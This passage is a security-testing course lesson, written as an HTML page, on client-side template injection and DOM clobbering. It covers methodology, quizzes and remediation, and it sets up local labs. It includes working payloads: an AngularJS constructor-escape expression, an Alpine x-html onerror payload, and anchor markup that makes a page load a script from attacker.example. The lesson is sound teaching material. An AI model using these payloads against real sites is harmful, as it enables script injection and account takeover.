@@ -1,0 +1,337 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>11.8 · WSTG-CLNT-14/15 · Client-side template injection &amp; DOM clobbering</title>
+<link rel="stylesheet" href="../../assets/course.css">
+</head>
+<body>
+<main>
+
+<nav class="topnav">
+  <a href="../../index.html">WSTG course</a>
+  <span>›</span><a href="index.html">Ch 11 · Client-side</a>
+  <span>›</span><span>Lesson 11.8</span>
+  <span class="spacer"></span>
+  <a href="../../reference/interview-bank.html">Interview bank</a>
+  <a href="../../reference/wstg-map.html">WSTG map</a>
+</nav>
+
+<p class="kicker">Chapter 11 · Client-side · Lesson 11.8 · WSTG-CLNT-14 + 15</p>
+<h1>Client-side template injection &amp; DOM clobbering</h1>
+<p class="subtitle">Making the framework run your expression, and making HTML alone rewrite a variable.</p>
+<div class="meta">
+  <span><b>Time</b> ~40 min</span>
+  <span><b>You'll be able to</b> fingerprint a client framework, confirm CSTI with a math probe and escape the sandbox, and clobber a global with nothing but <code>id</code>/<code>name</code></span>
+  <span><b>Primary source</b> <a href="https://wstg.owasp.org/latest/15-Client-side/14-Client-Side_Template_Injection/">WSTG 15.14</a> + <a href="https://wstg.owasp.org/latest/15-Client-side/15-DOM_Clobbering/">15.15</a></span>
+</div>
+
+<div class="callout mission">
+  <span class="label">Why this, for you</span>
+  <p><strong>Client VAPTs:</strong> these are the two "advanced XSS" patterns that defeat naive filters. CSTI turns a reflected string into code through the framework's own template engine, and DOM clobbering gets code execution with <em>only HTML</em> — no <code>&lt;script&gt;</code>, no event handler — so it slips past sanitizers that allow <code>id</code>/<code>name</code>. Both are high-severity and both make you look senior in a report.
+  <strong>Interviews:</strong> "What's CSTI and how is it different from SSTI?" and "how can HTML with no script run code?" are the questions that separate Practitioner from Expert.
+  <strong>OSCP / engagements:</strong> rarer, but when a Markdown/comment field keeps <code>id</code>/<code>name</code>, DOM clobbering is the trick that turns "harmless HTML injection" into XSS or a CSP bypass.</p>
+</div>
+
+<div class="panel no-print" style="border-left:3px solid var(--accent);">
+  <h4>First, 60 seconds of recall (7.7 &amp; 11.2)</h4>
+  <p class="muted" style="margin-top:0;">Say the answers out loud before reading on.</p>
+  <ol style="margin:0;">
+    <li>In the Injection chapter you probed SSTI with <code>{{7*7}}</code> → <code>49</code> on the <em>server</em>. If <code>49</code> appears but the template is rendered in the <em>browser</em>, what class is it?</li>
+    <li>In 11.2 you saw a sanitizer can allow markup it thinks is harmless. Why would a sanitizer keep an <code>&lt;a id="config"&gt;</code> tag?</li>
+    <li>What does the browser do with <code>&lt;a id="config"&gt;</code> besides draw a link?</li>
+  </ol>
+  <details><summary>Check yourself</summary>
+    <p>1. Client-Side Template Injection (CSTI) — same probe, but the template engine runs in the browser, so it's a DOM-based bug. 2. An anchor with only <code>id</code>/<code>name</code>/<code>href</code> can't execute code on its own, so most HTML sanitizers pass it. 3. Named access: any element with an <code>id</code> becomes a property of <code>window</code>, so <code>window.config</code> now refers to that anchor — the basis of DOM clobbering.</p>
+  </details>
+</div>
+
+<h2><span class="num">01</span>The key idea: two ways HTML becomes behaviour without a script tag</h2>
+<p>Both bugs turn allowed input into execution through indirect routes. <strong>CSTI (15.14)</strong> arises when <a href="https://wstg.owasp.org/latest/15-Client-side/14-Client-Side_Template_Injection/">a client-side framework (AngularJS, Vue, Alpine) embeds user input into the DOM where its template engine interprets it</a> — unlike server-side template injection, <a href="https://wstg.owasp.org/latest/15-Client-side/14-Client-Side_Template_Injection/">it happens entirely in the browser, and the payload must follow the engine's own syntax, like <code>{{7*7}}</code></a>, usually leading to XSS. <strong>DOM clobbering (15.15)</strong> abuses a legacy browser feature called <em>named access</em>: <a href="https://wstg.owasp.org/latest/15-Client-side/15-DOM_Clobbering/">every element with an <code>id</code> becomes a property of <code>window</code>, and <code>name</code> attributes create properties on <code>document</code> and forms</a>. By injecting markup with chosen <code>id</code>/<code>name</code> values, <a href="https://wstg.owasp.org/latest/15-Client-side/15-DOM_Clobbering/">an attacker makes a variable the app reads refer to an attacker-controlled element</a> — and since it only needs HTML, <a href="https://wstg.owasp.org/latest/15-Client-side/15-DOM_Clobbering/">it works where script injection is blocked</a>. The recurring question: <em>can my allowed input reach the framework's expression parser, or quietly replace a value the app trusts?</em></p>
+
+<h2><span class="num">02</span>Methodology card</h2>
+<p class="muted" style="margin-top:-.3rem;">The standing structure. Walk it top to bottom on every target.</p>
+<div class="method">
+  <div class="mhead">Test for CSTI &amp; DOM clobbering — how to test, in order</div>
+  <div class="mrow first"><div class="mnum">1</div><div class="mtext"><b>Test objective</b>Identify the client framework and whether user input reaches its template engine (CSTI), and whether user-supplied HTML keeping <code>id</code>/<code>name</code> can clobber a global or property the app reads into a sink (DOM clobbering).</div></div>
+  <div class="mrow"><div class="mnum">2</div><div class="mtext"><b>Where it lives / identifiers</b>CSTI: framework tells — <code>ng-app</code>/<code>ng-bind</code> (AngularJS 1.x), <code>ng-version</code>/<code>&lt;app-root&gt;</code> (Angular 2+), <code>v-</code> directives (Vue), <code>x-data</code>/<code>x-html</code> (Alpine) — plus any input reflected into the DOM. DOM clobbering: injection points that render user HTML and keep <code>id</code>/<code>name</code> (comments, profiles, Markdown), and JS that reads a possibly-undefined global/<code>document</code>/form property (<code>window.config || {}</code>, <code>if(window.isAdmin)</code>, <code>document.settings</code>) and uses it in a sink.</div></div>
+  <div class="mrow"><div class="mnum">3</div><div class="mtext"><b>First test case</b>CSTI: inject <code>{{7*7}}</code>; if the page renders <code>49</code>, the engine evaluated it — CSTI is present. DOM clobbering: inject <code>&lt;a id="wstgprobe"&gt;</code> and evaluate <code>window.wstgprobe</code> in the console — if it returns the element instead of <code>undefined</code>, the point can clobber.</div></div>
+  <div class="mrow"><div class="mnum">4</div><div class="mtext"><b>If no signal → escalate</b>CSTI: pin the version (AngularJS &lt;1.6 needs a sandbox escape; 1.6+ takes plain <code>constructor.constructor('alert(1)')()</code>), or use the engine-specific sink — Vue <code>v-html</code>, Alpine <code>x-html</code>, Angular <code>bypassSecurityTrustHtml</code>/JIT template, React <code>dangerouslySetInnerHTML</code>; check CSP for <code>unsafe-eval</code>, which makes it far easier. DOM clobbering: pick the markup for the value shape needed — a single global (<code>&lt;a id=x&gt;</code>), a string via <code>href</code> (<code>&lt;a id=x href=…&gt;</code>), a second-level property (two same-<code>id</code> anchors, one with <code>name</code>), a form-control property, or clobbering a built-in like <code>document.cookie</code> or <code>form.attributes</code> to break a filter.</div></div>
+  <div class="mrow"><div class="mnum">5</div><div class="mtext"><b>Confirm it's real</b>CSTI: an <code>alert(document.domain)</code> (or equivalent) actually executes via the template syntax in the target origin. DOM clobbering: the clobbered reference measurably changes behaviour — a script loads from your URL, a check like <code>if(window.isAdmin)</code> passes, a redirect fires. Demonstrate safely first by reading <code>String(window.x)</code> in the console before chaining to a live sink. Capture the payload and the effect.</div></div>
+  <div class="mrow"><div class="mnum">6</div><div class="mtext"><b>False positives / red herrings</b>CSTI: a framework that auto-escapes interpolation so <code>{{7*7}}</code> renders literally (modern Angular/React don't scan the DOM for user templates); CSP without <code>unsafe-eval</code> blocking the engine. DOM clobbering: a sanitizer that strips the <code>id</code>/<code>name</code> value you need (DOMPurify removes values clashing with built-ins like <code>cookie</code> but keeps <code>config</code>); a global the app declares itself with <code>var</code>/<code>function</code> (which beats the element); and the nested-frame technique failing because the frame hasn't loaded when the code reads the reference.</div></div>
+  <div class="mrow stop"><div class="mnum">7</div><div class="mtext"><b>When to stop → "not applicable"</b>CSTI: the framework auto-escapes user input, no runtime template compilation or <code>bypassSecurityTrust*</code>/<code>v-html</code>/<code>dangerouslySetInnerHTML</code> on untrusted data, and CSP forbids <code>unsafe-eval</code>. DOM clobbering: user HTML can't keep <code>id</code>/<code>name</code> (or they're isolated with a prefix), and scripts declare variables explicitly and type-validate values read from the DOM. Then record it as sound.</div></div>
+  <div class="mrow impact"><div class="mnum">8</div><div class="mtext"><b>Business impact</b>CSTI is XSS via the template engine, often bypassing filters tuned for HTML/JS syntax — session theft and account takeover in the app's origin. DOM clobbering reaches XSS, open redirect, a bypassed client-side security check, or even a <code>strict-dynamic</code> CSP bypass, all from markup a sanitizer deemed harmless.</div></div>
+</div>
+
+<h2><span class="num">03</span>CSTI by framework, and the clobbering toolkit</h2>
+<table>
+  <thead><tr><th>Framework</th><th>Tell</th><th>Probe / sink</th></tr></thead>
+  <tbody>
+    <tr><td><b>AngularJS 1.x</b></td><td><code>ng-app</code>, <code>ng-bind</code>, <code>ng-model</code></td><td><code>{{7*7}}</code>; 1.6+: <code>{{constructor.constructor('alert(1)')()}}</code></td></tr>
+    <tr><td><b>Angular 2+</b></td><td><code>ng-version</code>, <code>&lt;app-root&gt;</code></td><td>auto-escapes; look for JIT templates / <code>bypassSecurityTrustHtml</code></td></tr>
+    <tr><td><b>Vue.js</b></td><td><code>v-if</code>, <code>v-for</code>, <code>Vue</code> global</td><td><code>{{7*7}}</code>; sink <code>v-html</code>; 2.x: <code>{{_v.constructor('alert(1)')()}}</code></td></tr>
+    <tr><td><b>Alpine.js</b></td><td><code>x-data</code>, <code>x-html</code></td><td><code>&lt;div x-data x-html="'&lt;img src=x onerror=alert(1)&gt;'"&gt;</code></td></tr>
+    <tr><td><b>React</b></td><td>JSX (compiled), no DOM template scan</td><td>generally safe; <code>dangerouslySetInnerHTML</code> = DOM XSS</td></tr>
+  </tbody>
+</table>
+<p class="muted">CSTI's quirk is that the payload follows the <em>template engine's</em> grammar, not HTML — which is exactly why an HTML/JS-oriented filter misses it. And the version matters: AngularJS before 1.6 ran expressions in a sandbox you must break out of; <a href="https://wstg.owasp.org/latest/15-Client-side/14-Client-Side_Template_Injection/">the sandbox was removed in 1.6, so the plain <code>constructor.constructor</code> payload is enough there</a>.</p>
+
+<h3>DOM clobbering: the markup → value map</h3>
+<table>
+  <thead><tr><th>Markup</th><th>What the reference becomes</th></tr></thead>
+  <tbody>
+    <tr><td><code>&lt;a id="x"&gt;</code></td><td><code>window.x</code> → the anchor element</td></tr>
+    <tr><td><code>&lt;a id="x" href="//attacker/"&gt;</code></td><td><code>String(window.x)</code> → the <code>href</code> value (incl. <code>javascript:</code>)</td></tr>
+    <tr><td><code>&lt;a id="x"&gt;&lt;a id="x" name="y" href="//attacker/"&gt;</code></td><td><code>String(window.x.y)</code> → the <code>href</code> (second-level)</td></tr>
+    <tr><td><code>&lt;form id="x"&gt;&lt;input id="y"&gt;</code></td><td><code>window.x.y</code> → the input element</td></tr>
+    <tr><td><code>&lt;img name="cookie"&gt;</code></td><td><code>document.cookie</code> → the image (breaks the real property)</td></tr>
+  </tbody>
+</table>
+<p class="muted">WSTG's worked example: a page runs <code>const config = window.config || {}; script.src = config.url || "/static/default.js";</code>. A comment of <code>&lt;a id="config"&gt;&lt;a id="config" name="url" href="https://attacker.example/evil.js"&gt;</code> survives DOMPurify's defaults, makes <code>window.config</code> an <code>HTMLCollection</code>, <code>config.url</code> the second anchor, and <code>script.src</code> its <code>href</code> — loading attacker JS in the app's origin. Remember: a global declared with <code>var</code>/<code>function</code> beats the element, so clobbering only works on references the app never defined.</p>
+
+<div class="diagram panel" style="border:1px solid var(--rule);border-radius:8px;padding:.9rem;">
+<svg viewBox="0 0 640 300" xmlns="http://www.w3.org/2000/svg" font-family="var(--sans)" font-size="12.5" role="img" aria-label="CSTI runs an injected template expression through the engine; DOM clobbering replaces a global with an attacker element that feeds a sink">
+  <text x="320" y="20" text-anchor="middle" font-weight="700" fill="var(--accent)">Two routes from allowed input to code</text>
+
+  <text x="158" y="44" text-anchor="middle" font-weight="700" fill="var(--muted)" font-size="11">CSTI</text>
+  <g>
+    <rect x="34" y="56" width="248" height="40" rx="6" fill="none" stroke="var(--rule)"/>
+    <text x="158" y="73" text-anchor="middle" font-size="10.5">input reflected into the DOM</text>
+    <text x="158" y="88" text-anchor="middle" font-size="10" fill="var(--muted)">inject {{ 7*7 }}</text>
+  </g>
+  <text x="158" y="114" text-anchor="middle" fill="var(--muted)" font-size="16">↓ engine evaluates</text>
+  <g>
+    <rect x="34" y="124" width="248" height="36" rx="6" fill="var(--accent)" opacity="0.10" stroke="var(--accent)" opacity="0.6"/>
+    <text x="158" y="146" text-anchor="middle" font-size="10.5" fill="var(--ink)">renders 49 → CSTI confirmed</text>
+  </g>
+  <text x="158" y="178" text-anchor="middle" fill="var(--muted)" font-size="16">↓ escalate</text>
+  <g>
+    <rect x="34" y="188" width="248" height="52" rx="6" fill="var(--bad)" opacity="0.10" stroke="var(--bad)" opacity="0.6"/>
+    <text x="158" y="207" text-anchor="middle" font-size="9.5" fill="var(--ink)">{{constructor.constructor('alert(1)')()}}</text>
+    <text x="158" y="223" text-anchor="middle" font-size="9.5" fill="var(--muted)">(AngularJS 1.6+ · sandbox escape &lt;1.6)</text>
+    <text x="158" y="235" text-anchor="middle" font-size="9" fill="var(--muted)">→ XSS in the app's origin</text>
+  </g>
+
+  <text x="482" y="44" text-anchor="middle" font-weight="700" fill="var(--muted)" font-size="11">DOM CLOBBERING</text>
+  <g>
+    <rect x="358" y="56" width="248" height="52" rx="6" fill="none" stroke="var(--rule)"/>
+    <text x="482" y="74" text-anchor="middle" font-size="9.5">comment (HTML only, sanitizer OK):</text>
+    <text x="482" y="90" text-anchor="middle" font-size="9">&lt;a id=config&gt;&lt;a id=config name=url</text>
+    <text x="482" y="102" text-anchor="middle" font-size="9">href="//attacker/evil.js"&gt;</text>
+  </g>
+  <text x="482" y="124" text-anchor="middle" fill="var(--muted)" font-size="16">↓ named access</text>
+  <g>
+    <rect x="358" y="134" width="248" height="36" rx="6" fill="var(--accent)" opacity="0.10" stroke="var(--accent)" opacity="0.6"/>
+    <text x="482" y="150" text-anchor="middle" font-size="9.5" fill="var(--ink)">window.config = HTMLCollection</text>
+    <text x="482" y="163" text-anchor="middle" font-size="9">String(config.url) → the href</text>
+  </g>
+  <text x="482" y="186" text-anchor="middle" fill="var(--muted)" font-size="16">↓ app reads it</text>
+  <g>
+    <rect x="358" y="196" width="248" height="44" rx="6" fill="var(--bad)" opacity="0.10" stroke="var(--bad)" opacity="0.6"/>
+    <text x="482" y="214" text-anchor="middle" font-size="9.5" fill="var(--ink)">script.src = config.url</text>
+    <text x="482" y="228" text-anchor="middle" font-size="9" fill="var(--muted)">→ loads attacker JS → XSS</text>
+  </g>
+
+  <text x="320" y="262" text-anchor="middle" fill="var(--muted)" font-size="10.5">CSTI defeats HTML/JS filters (template grammar); DOM clobbering needs no script at all.</text>
+  <text x="320" y="278" text-anchor="middle" fill="var(--muted)" font-size="10.5">Confirm safely in the console first — String(window.x) — before chaining to a live sink.</text>
+</svg>
+</div>
+
+<h2><span class="num">04</span>Hands-on — a CSTI escape and a clobbered script URL</h2>
+<div class="callout ask"><span class="label">Where to run this (Windows + WSL)</span><p>Modern Angular (Juice Shop) auto-escapes, so CSTI needs a legacy AngularJS page — you'll serve one locally in WSL. The DOM-clobbering demo also runs from a local PoC so you can watch the clobbered value in the console. Keep DevTools open throughout; the PortSwigger CSTI and DOM-clobbering labs (both Expert) are where you exploit a full live chain.</p></div>
+
+<ol class="steps">
+  <li><b>Fingerprint the framework</b>
+<pre><code><span class="c"># grep the page/bundle for framework tells</span>
+curl.exe -s http://localhost:3000 | Select-String "ng-version","ng-app","v-bind","x-data"</code></pre>
+<p class="explain">You're deciding which engine (if any) parses templates in the browser. <code>ng-version</code> means Angular 2+ (auto-escaping — CSTI needs a JIT/<code>bypassSecurityTrust</code> sink), while <code>ng-app</code>/<code>ng-bind</code> would mean classic AngularJS, which scans the DOM and is directly injectable.</p></li>
+
+  <li><b>Serve a legacy AngularJS page and confirm CSTI</b>
+<pre><code><span class="c"># AngularJS 1.6 page that drops the ?q= value into an ng-bound div</span>
+printf '%s' '&lt;script src="https://ajax.googleapis.com/ajax/libs/angularjs/1.6.0/angular.min.js"&gt;&lt;/script&gt;
+&lt;div ng-app&gt;&lt;div&gt;{{q}}&lt;/div&gt;&lt;script&gt;document.querySelector("[ng-app] div").textContent=new URLSearchParams(location.search).get("q")||""&lt;/script&gt;&lt;/div&gt;' &gt; ~/clnt/csti.html
+cd ~/clnt &amp;&amp; python3 -m http.server 8080
+<span class="c"># then probe:</span>
+http://localhost:8080/csti.html?q={{7*7}}</code></pre>
+<p class="explain">The page writes your <code>q</code> into an <code>ng-app</code> region, so AngularJS compiles it. <code>{{7*7}}</code> rendering as <code>49</code> confirms the engine evaluated your expression — the CSTI signal (beat 3).</p></li>
+
+  <li><b>Escalate to script execution</b>
+<pre><code><span class="c"># AngularJS 1.6 removed the expression sandbox, so the plain constructor payload runs</span>
+http://localhost:8080/csti.html?q={{constructor.constructor('alert(document.domain)')()}}</code></pre>
+<p class="explain"><code>constructor.constructor</code> reaches the <code>Function</code> constructor and builds a function that runs your code — <code>alert(document.domain)</code> fires in the page's origin. On AngularJS &lt;1.6 you'd need a version-specific sandbox escape; on 1.6+ this is enough.</p></li>
+
+  <li><b>Build the DOM-clobbering target</b>
+<pre><code><span class="c"># a page that loads an optional script from an undefined global (WSTG's pattern)</span>
+printf '%s' '&lt;div id=comments&gt;&lt;/div&gt;&lt;script&gt;document.getElementById("comments").innerHTML=decodeURIComponent(location.hash.slice(1));
+var config=window.config||{};var s=document.createElement("script");s.src=config.url||"/static/default.js";document.body.appendChild(s)&lt;/script&gt;' &gt; ~/clnt/clob.html</code></pre>
+<p class="explain">This mimics an app that renders a "comment" (here from the fragment) and later reads <code>window.config.url</code> to choose a script. The app never defines <code>window.config</code>, so normally it loads the default — the clobberable reference (beat 2).</p></li>
+
+  <li><b>Clobber the reference and prove it</b>
+<pre><code><span class="c"># a comment of two same-id anchors; the 2nd carries name=url + the attacker href</span>
+http://localhost:8080/clob.html#&lt;a id="config"&gt;&lt;/a&gt;&lt;a id="config" name="url" href="http://localhost:9001/evil.js"&gt;&lt;/a&gt;
+<span class="c"># then, safely, read it in the console:</span>
+String(window.config.url)</code></pre>
+<p class="explain">No script, no event handler — just two anchors. <code>window.config</code> becomes an <code>HTMLCollection</code>, <code>config.url</code> the second anchor, and <code>String(config.url)</code> returns your URL, so <code>script.src</code> loads <code>evil.js</code> from your server. Confirm with the console read first (safe), then watch the Network tab fetch your script.</p></li>
+
+  <li><b>Apply the stop rule</b>
+<p class="explain" style="font-family:var(--sans);">You fingerprinted the engine, confirmed CSTI with <code>{{7*7}}</code> and escaped to <code>alert(document.domain)</code>, and clobbered <code>window.config</code> with HTML alone to redirect a script load. Write each up with the payload and the proof. If the framework auto-escaped interpolation (no <code>v-html</code>/<code>bypassSecurityTrust</code>/JIT), CSP forbade <code>unsafe-eval</code>, and user HTML couldn't keep <code>id</code>/<code>name</code> while scripts declared their variables explicitly, you'd record "template escaping and named-access hardening in place — not vulnerable."</p></li>
+</ol>
+
+<h2><span class="num">05</span>Practice — write the payload</h2>
+<div class="exercise panel" data-exercise>
+  <div class="task" data-model="{{constructor.constructor('alert(document.domain)')()}}">
+    <p class="task-text"><b>1.</b> Write an AngularJS (1.6+) CSTI payload that executes script via the template engine.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"\\{\\{", "ok":"Uses template interpolation", "miss":"Wrap it in {{ }} template syntax"},
+        {"re":"constructor", "ok":"Reaches the Function constructor", "miss":"Use constructor.constructor to reach Function"},
+        {"re":"alert|document\\.domain", "ok":"Proves execution", "miss":"Call alert(document.domain)"} ]
+    </script>
+    <p class="model-note">On AngularJS &lt;1.6 you'd need a version-specific sandbox escape; 1.6 removed the sandbox.</p>
+  </div>
+  <div class="task" data-model='&lt;a id="config"&gt;&lt;/a&gt;&lt;a id="config" name="url" href="https://attacker.example/evil.js"&gt;&lt;/a&gt;'>
+    <p class="task-text"><b>2.</b> Write DOM-clobbering markup that makes <code>String(window.config.url)</code> return an attacker URL (for a <code>script.src = config.url</code> sink).</p>
+    <script type="application/json" class="checks">
+      [ {"re":"id=\"?config|id='config", "ok":"Clobbers window.config", "miss":"Give the element id=config"},
+        {"re":"name=\"?url|name='url", "ok":"Builds the second-level .url property", "miss":"Add name=url for the config.url reference"},
+        {"re":"href=.*attacker|href=.*https?://", "ok":"Supplies the attacker URL via href", "miss":"Put the attacker URL in href (string-valued via <a>)"} ]
+    </script>
+    <p class="model-note">Two anchors sharing <code>id=config</code> make <code>window.config</code> an <code>HTMLCollection</code>; the one with <code>name=url</code> becomes <code>config.url</code>.</p>
+  </div>
+  <div class="task" data-model='&lt;div x-data="" x-html="&apos;&lt;img src=x onerror=alert(document.domain)&gt;&apos;"&gt;&lt;/div&gt;'>
+    <p class="task-text"><b>3.</b> Write an Alpine.js CSTI payload that executes script via the <code>x-html</code> directive.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"x-html|v-html", "ok":"Uses an HTML-rendering directive", "miss":"Use x-html (Alpine) / v-html (Vue)"},
+        {"re":"<img|onerror|<script", "ok":"Carries an executing payload", "miss":"Include an element that runs code (img onerror)"},
+        {"re":"alert|document\\.domain", "ok":"Proves execution", "miss":"Call alert(document.domain)"} ]
+    </script>
+    <p class="model-note">Vue's equivalent is <code>v-html</code>; both render their value as HTML, so an <code>onerror</code> fires.</p>
+  </div>
+</div>
+
+<h2><span class="num">06</span>Recall check</h2>
+<div class="quiz panel" data-quiz>
+  <div class="q" data-answer="2">
+    <p class="q-text">1. How does CSTI differ from server-side template injection (SSTI)?</p>
+    <ol class="q-options">
+      <li>CSTI only affects APIs, never web pages</li>
+      <li>CSTI's template is evaluated by the framework in the browser, not on the server</li>
+      <li>CSTI cannot lead to code execution, only to defacement</li>
+      <li>CSTI requires the attacker to control the server's template files</li>
+    </ol>
+    <div class="q-explain">Same probe syntax, but the engine runs client-side — making CSTI a DOM-based bug you find by reflecting input into a framework-parsed region.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">2. You inject <code>{{7*7}}</code> and the page shows <code>49</code>. What does that tell you?</p>
+    <ol class="q-options">
+      <li>The template engine evaluated your expression — CSTI is present</li>
+      <li>The server's math library is misconfigured</li>
+      <li>The input was HTML-encoded and is safe</li>
+      <li>The browser cached a previous response</li>
+    </ol>
+    <div class="q-explain">Rendering the computed result (not the literal braces) means your input reached and was evaluated by the client-side template engine.</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">3. What browser feature does DOM clobbering abuse?</p>
+    <ol class="q-options">
+      <li>Service worker caching</li>
+      <li>The CSP nonce mechanism</li>
+      <li>WebSocket framing</li>
+      <li>Named access — elements with <code>id</code>/<code>name</code> become properties of <code>window</code>/<code>document</code></li>
+    </ol>
+    <div class="q-explain">An element's <code>id</code> creates a <code>window</code> property; injecting chosen <code>id</code>/<code>name</code> values replaces a reference the app reads.</div>
+  </div>
+  <div class="q" data-answer="3">
+    <p class="q-text">4. Why can DOM clobbering work even when the sanitizer strips all scripts and event handlers?</p>
+    <ol class="q-options">
+      <li>Because sanitizers never remove <code>&lt;script&gt;</code> tags</li>
+      <li>Because it injects a hidden <code>&lt;script&gt;</code> inside an attribute</li>
+      <li>Because it needs only inert markup (an <code>&lt;a&gt;</code> with <code>id</code>/<code>name</code>) that sanitizers typically allow</li>
+      <li>Because it disables the sanitizer first</li>
+    </ol>
+    <div class="q-explain">The payload executes no code itself; it only renames a reference, so markup that looks harmless passes the filter and still changes behaviour.</div>
+  </div>
+  <div class="q" data-answer="2">
+    <p class="q-text">5. In WSTG's example, why does <code>script.src = config.url</code> end up loading the attacker's script?</p>
+    <ol class="q-options">
+      <li>Because <code>config.url</code> is fetched from the server over HTTP</li>
+      <li>Two same-<code>id</code> anchors make <code>window.config</code> a collection, and <code>config.url</code> (a <code>name</code>d anchor) stringifies to its <code>href</code></li>
+      <li>Because DOMPurify injects the attacker URL</li>
+      <li>Because <code>script.src</code> always defaults to the last link on the page</li>
+    </ol>
+    <div class="q-explain">The clobbered <code>config.url</code> is an anchor whose string value is its <code>href</code>; assigning it to <code>src</code> loads that URL.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">6. <span class="muted">(from 7.7)</span> Which single difference most changes how you <em>exploit</em> template injection versus ordinary XSS?</p>
+    <ol class="q-options">
+      <li>The payload must follow the template engine's syntax, not just HTML/JS</li>
+      <li>Template injection can never use <code>alert()</code></li>
+      <li>Template injection only works over HTTP/2</li>
+      <li>Template injection requires a valid CSRF token</li>
+    </ol>
+    <div class="q-explain">CSTI/SSTI payloads are expressions in the engine's grammar (e.g. <code>{{…}}</code>), which is why HTML/JS-oriented filters miss them.</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">7. <span class="muted">(from 11.2)</span> A comment field runs user input through DOMPurify, which keeps <code>&lt;a id="config"&gt;</code>. Is that safe?</p>
+    <ol class="q-options">
+      <li>Yes — DOMPurify removes everything dangerous by design</li>
+      <li>Yes — anchors can never affect JavaScript</li>
+      <li>No — but only if the comment also contains a <code>&lt;script&gt;</code></li>
+      <li>No — the surviving <code>id</code> can clobber a global the app reads, turning allowed markup into behaviour</li>
+    </ol>
+    <div class="q-explain">DOMPurify keeps values like <code>config</code> (it only strips ones clashing with built-ins); a kept <code>id</code> is exactly what DOM clobbering needs.</div>
+  </div>
+</div>
+
+<h2><span class="num">07</span>Interview drill — the five angles</h2>
+<p class="muted" style="margin-top:-.3rem;">Say each answer out loud. The green line is what you deliver in the room.</p>
+
+<div class="ivq"><span class="ivt">A · Concept</span>
+  <p class="ivqq">What is client-side template injection?</p>
+  <p class="ivsay">"CSTI is when a client-side framework — AngularJS, Vue, Alpine — embeds user input into the DOM where its template engine evaluates it, so an injected expression runs in the browser. It's the client-side cousin of SSTI: same <code>{{7*7}}</code> probe, but the engine is in the page, not the server, which makes it a DOM-based bug. The twist is the payload has to be valid template syntax, so filters tuned for HTML or JavaScript often miss it, and it usually ends in XSS."</p>
+</div>
+<div class="ivq"><span class="ivt">B · Methodology</span>
+  <p class="ivqq">How do you test for CSTI and DOM clobbering?</p>
+  <p class="ivsay">"CSTI: I fingerprint the framework from its tells, find input reflected into a template-parsed region, and inject <code>{{7*7}}</code> — <code>49</code> confirms it. Then I pin the version and escalate with the engine's syntax, like <code>constructor.constructor('alert(1)')()</code> on AngularJS 1.6+, or the <code>v-html</code>/<code>x-html</code> sink, and I check CSP for <code>unsafe-eval</code>. DOM clobbering: I find where user HTML keeps <code>id</code>/<code>name</code>, probe with <code>&lt;a id=wstgprobe&gt;</code> and read <code>window.wstgprobe</code> in the console, then find a script reading an undefined global into a sink and craft the markup — single element, <code>href</code>-string, or two same-id anchors for a second-level property."</p>
+</div>
+<div class="ivq"><span class="ivt disc">C · Discriminator</span>
+  <p class="ivqq">Your <code>{{7*7}}</code> renders literally as <code>{{7*7}}</code>. Does that rule out client-side template injection?</p>
+  <p class="ivsay">"It means the plain interpolation path isn't vulnerable — modern Angular and React auto-escape and don't scan the DOM for user templates, so <code>49</code> won't appear. But I don't close it yet. I check for the framework-specific sinks that reintroduce the risk: a component whose template is built from user input and compiled at runtime, <code>bypassSecurityTrustHtml</code> or an <code>[innerHTML]</code> binding on untrusted data in Angular, <code>v-html</code> in Vue, <code>dangerouslySetInnerHTML</code> in React. If none of those touch user input and CSP blocks <code>unsafe-eval</code>, then it's genuinely not present."</p>
+</div>
+<div class="ivq"><span class="ivt">D · Remediation</span>
+  <p class="ivqq">How are CSTI and DOM clobbering fixed?</p>
+  <p class="ivsay">"CSTI: never render user input as a template or HTML — use text bindings (<code>ng-bind</code>, <code>{{ }}</code> that auto-escape, <code>v-text</code>, <code>textContent</code>), avoid <code>bypassSecurityTrust*</code>/<code>v-html</code>/<code>dangerouslySetInnerHTML</code> on untrusted data, sanitize with DOMPurify if HTML is required, compile templates ahead of time, drop <code>unsafe-eval</code> from the CSP, and migrate off end-of-life AngularJS/Vue 2. DOM clobbering: declare variables explicitly and reference them directly instead of reading undefined globals, type-validate anything read from the DOM, and sanitize user HTML with a library that isolates <code>id</code>/<code>name</code> — DOMPurify's <code>SANITIZE_NAMED_PROPS</code> prefixes them so they can't clobber app names."</p>
+</div>
+<div class="ivq"><span class="ivt">E · Scenario</span>
+  <p class="ivqq">A blog lets users post comments as sanitized HTML, and the page later loads an optional widget script. What do you test?</p>
+  <p class="ivsay">"DOM clobbering of the widget's config. I confirm the sanitizer keeps <code>id</code>/<code>name</code> by posting <code>&lt;a id=wstgprobe&gt;</code> and reading <code>window.wstgprobe</code>. Then I read the script that loads the widget — if it does something like <code>const config = window.config || {}; script.src = config.url</code>, I post the two-anchor <code>config</code>/<code>url</code> comment pointing at my JS. I prove it safely first by reading <code>String(window.config.url)</code> in the console, then show the Network tab loading my script in the blog's origin. I rate it as XSS achieved with sanitized HTML alone and recommend isolating named props and declaring the variable explicitly."</p>
+</div>
+
+<p class="muted">These are saved in the growing <a href="../../reference/interview-bank.html#clientside">interview bank</a> too.</p>
+
+<div class="callout ask">
+  <span class="label">Ask your teacher</span>
+  <p>Run the AngularJS CSTI escape and the <code>config</code> clobber, and paste the <code>alert(document.domain)</code> and the <code>String(window.config.url)</code> you get in the console. We'll decide severity and talk through why a sanitizer that "passed" the input still led to execution.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Primary source: read this next</span>
+  <p><a href="https://wstg.owasp.org/latest/15-Client-side/14-Client-Side_Template_Injection/">WSTG 15.14 — Client-side Template Injection</a> and <a href="https://wstg.owasp.org/latest/15-Client-side/15-DOM_Clobbering/">15.15 — DOM Clobbering</a>. ~15 minutes. The 15.15 "Clobbering Techniques" table and the DOMPurify <code>config</code>/<code>url</code> worked example are the parts you'll copy straight into a test.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Practice labs</span>
